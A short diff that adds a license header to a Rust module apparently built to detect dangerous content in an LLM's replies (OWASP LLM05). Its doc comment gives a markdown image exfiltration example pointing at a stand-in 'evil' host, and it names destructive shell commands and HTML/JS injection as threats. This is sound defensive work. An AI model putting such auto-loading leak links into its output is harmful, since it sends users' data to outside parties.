@@ -1,3 +1,6 @@
+// SPDX-License-Identifier: Apache-2.0
+// Copyright (C) 2026 Arthur Lin (carbon-evolution)
+
 //! Improper Output Handling (OWASP LLM05): dangerous content in the *model's reply* —
 //! destructive shell commands, HTML/JS injection, and markdown link/image
 //! data-exfiltration (`![x](https://evil/?leak=…)`, a classic auto-loading leak vector).
